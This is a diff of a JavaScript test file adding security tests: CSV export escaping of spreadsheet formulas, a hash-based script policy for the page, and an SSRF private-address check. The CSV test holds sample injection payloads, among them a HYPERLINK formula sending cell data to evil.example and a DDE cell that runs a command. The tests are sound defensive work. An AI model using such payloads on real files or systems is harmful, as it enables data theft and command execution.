@@ -18,6 +18,14 @@ describe("tracker CSV", () => {
     expect(toCsv(rows)).toBe(text);
   });
 
+  test("a cell Excel would run as a formula is written as text and read back as it was", () => {
+    const evil = ['=HYPERLINK("https://evil.example/?"&B2,"Open")', "+cmd|' /C calc'!A0", "-2+3", "@SUM(1)", "\tTab"];
+    const text = toCsv([["role"], ...evil.map(v => [v]), ["-5"], ["+34 600 000 000"], ["2026-12-05"]]);
+    for (const line of text.trim().split("\n").slice(1, 6)) expect(line.replace(/^"/, "")[0]).toBe("'");
+    expect(text).toContain("\n-5\n"); // a plain number is still a number
+    expect(parseCsv(text).slice(1).map(r => r[0])).toEqual([...evil, "-5", "+34 600 000 000", "2026-12-05"]);
+  });
+
   test("accepts CRLF and a BOM, and skips blank lines", () => {
     expect(parseCsv("﻿a,b\r\n1,2\r\n\r\n3,4")).toEqual([["a", "b"], ["1", "2"], ["3", "4"]]);
   });
@@ -141,6 +149,14 @@ test("the window's script has no syntax errors", async () => {
   expect(html.slice(html.indexOf("<script>") + 9, html.lastIndexOf("</script>"))).toBe(SCRIPT);
   expect(html).toContain("</style>\n</head>");
   expect(() => new Function(SCRIPT)).not.toThrow();
+});
+
+test("only the window's own two inline scripts may run: no 'unsafe-inline' for scripts", async () => {
+  const { INDEX_HTML: html, SCRIPT_HASHES } = await import("./web/page");
+  const { createHash } = require("node:crypto");
+  expect(SCRIPT_HASHES).toHaveLength(2);
+  expect(SCRIPT_HASHES).toContain(`'sha256-${createHash("sha256").update(html.slice(html.indexOf("<script>") + 8, html.lastIndexOf("</script>"))).digest("base64")}'`);
+  expect(html).not.toMatch(/<[^>]+\son[a-z]+\s*=/i); // an on...= attribute would no longer run
 });
 
 describe("documents, alerts and updates", () => {
@@ -431,6 +447,10 @@ describe("audit fixes", () => {
     const { privateAddress, publicUrl } = require("./posting");
     for (const ip of ["127.0.0.1", "10.1.2.3", "172.20.0.1", "192.168.1.1", "169.254.169.254", "100.64.0.1", "0.0.0.0", "::1", "fd00::1", "fe80::1", "::ffff:192.168.0.1"]) expect(privateAddress(ip)).toBe(true);
     for (const ip of ["8.8.8.8", "172.32.0.1", "2a00:1450::1"]) expect(privateAddress(ip)).toBe(false);
+    // IPv6 that carries a private IPv4 inside, tunnels and reserved ranges (2026 audit)
+    for (const ip of ["::127.0.0.1", "::7f00:1", "64:ff9b::7f00:1", "64:ff9b::192.168.0.1", "64:ff9b:1::1", "2002:7f00:1::", "2002:c0a8:101::1", "2001:0:4136:e378::1", "2001:db8::1", "ff02::1",
+      "::ffff:7f00:1", "198.18.0.1", "192.0.0.1", "203.0.113.5", "999.1.1.1", "not-an-ip"]) expect(privateAddress(ip)).toBe(true);
+    for (const ip of ["64:ff9b::8.8.8.8", "2002:808:808::1", "::ffff:8.8.8.8", "2606:4700::1111"]) expect(privateAddress(ip)).toBe(false);
     for (const url of ["https://127.0.0.1/", "https://localhost:8080/", "https://radar.localhost/", "https://[::1]/", "http://8.8.8.8/", "nonsense"]) expect(await publicUrl(url)).toBe(false);
     expect(await publicUrl("https://8.8.8.8/jobs")).toBe(true);
   });
